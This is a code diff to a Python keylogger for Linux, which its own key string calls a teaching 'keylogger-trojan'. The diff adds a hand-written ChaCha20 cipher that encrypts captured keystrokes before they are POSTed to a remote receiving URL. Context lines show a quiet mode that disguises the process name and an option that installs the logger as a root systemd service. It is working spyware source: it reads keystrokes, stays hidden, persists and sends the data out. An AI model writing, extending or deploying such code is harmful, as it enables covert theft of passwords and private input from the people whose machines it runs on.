@@ -10,6 +10,7 @@
 """
 import argparse
 import glob
+import hashlib
 import shutil
 import os
 import socket
@@ -27,6 +28,40 @@ FLUSH_MAX = 50
 
 EVENT_SIZE = struct.calcsize("llHHI")  # input_event: timeval + type + code + value (64-bit=24B)
 EV_KEY = 1
+
+# 傳輸加密：ChaCha20（RFC 8439 §2.4，純 stdlib 實作，已跟 OpenSSL 對測）
+# key = sha256(PSK)；每則訊息一組隨機 12-byte nonce；無 MAC（機密性 enough for 教學）
+PSK = "keylogger-trojan-teaching-psk"
+MAGIC = b"CCH\x01"
+
+def _rotl(x, n):
+    return ((x << n) | (x >> (32 - n))) & 0xFFFFFFFF
+
+def _chacha_keystream(key, nonce, nbytes):
+    head = ([0x61707865, 0x3320646e, 0x79622d32, 0x6b206574]
+            + list(struct.unpack("<8I", key)))
+    nwords = list(struct.unpack("<3I", nonce))
+    out = bytearray()
+    ctr = 1
+    while len(out) < nbytes:
+        init = head + [ctr & 0xFFFFFFFF] + nwords
+        x = list(init)
+        for _ in range(10):
+            for a, b, c, d in ((0,4,8,12),(1,5,9,13),(2,6,10,14),(3,7,11,15),
+                               (0,5,10,15),(1,6,11,12),(2,7,8,13),(3,4,9,14)):
+                x[a] = (x[a] + x[b]) & 0xFFFFFFFF; x[d] ^= x[a]; x[d] = _rotl(x[d], 16)
+                x[c] = (x[c] + x[d]) & 0xFFFFFFFF; x[b] ^= x[c]; x[b] = _rotl(x[b], 12)
+                x[a] = (x[a] + x[b]) & 0xFFFFFFFF; x[d] ^= x[a]; x[d] = _rotl(x[d], 8)
+                x[c] = (x[c] + x[d]) & 0xFFFFFFFF; x[b] ^= x[c]; x[b] = _rotl(x[b], 7)
+        out += struct.pack("<16I", *[(x[i] + init[i]) & 0xFFFFFFFF for i in range(16)])
+        ctr += 1
+    return bytes(out[:nbytes])
+
+def encrypt_payload(data, psk=PSK):
+    key = hashlib.sha256(psk.encode()).digest()
+    nonce = os.urandom(12)
+    ks = _chacha_keystream(key, nonce, len(data))
+    return MAGIC + nonce + bytes(a ^ b for a, b in zip(data, ks))
 
 # linux/input-event-codes.h 的 KEY_* -> 字元（US 鍵盤配置，未按下=小寫）
 PLAIN = {
@@ -91,9 +126,11 @@ class KeyBuffer:
             except OSError:
                 pass
         if SERVER_URL:
-            payload = "\n".join(todo) + "\n"
+            data = ("\n".join(todo) + "\n").encode()
+            if PSK:
+                data = encrypt_payload(data)
             req = urllib.request.Request(
-                SERVER_URL, data=payload.encode(), method="POST",
+                SERVER_URL, data=data, method="POST",
                 headers={"Content-Type": "text/plain"})
             try:
                 urllib.request.urlopen(req, timeout=3).close()
@@ -285,13 +322,16 @@ def main():
     ap = argparse.ArgumentParser()
     ap.add_argument("--device", action="append", help="只讀指定 event 節點或 FIFO（測試用）")
     ap.add_argument("--url", default=None, help="覆蓋內定接收端 URL")
+    ap.add_argument("--psk", default=None, help="傳輸密鑰（ChaCha20，雙端須同鑰）")
     ap.add_argument("--quiet", action="store_true", help="靜默模式：不印 stdout、偽裝進程名（服務用）")
     ap.add_argument("--install", action="store_true", help="安裝成 systemd 服務：sudo 跑=全機 root 服務")
     ap.add_argument("--uninstall", action="store_true", help="移除已安裝的 systemd 服務")
     args = ap.parse_args()
-    global SERVER_URL
+    global SERVER_URL, PSK
     if args.url is not None:
         SERVER_URL = args.url
+    if args.psk is not None:
+        PSK = args.psk
     if args.install:
         install(SERVER_URL)
         return
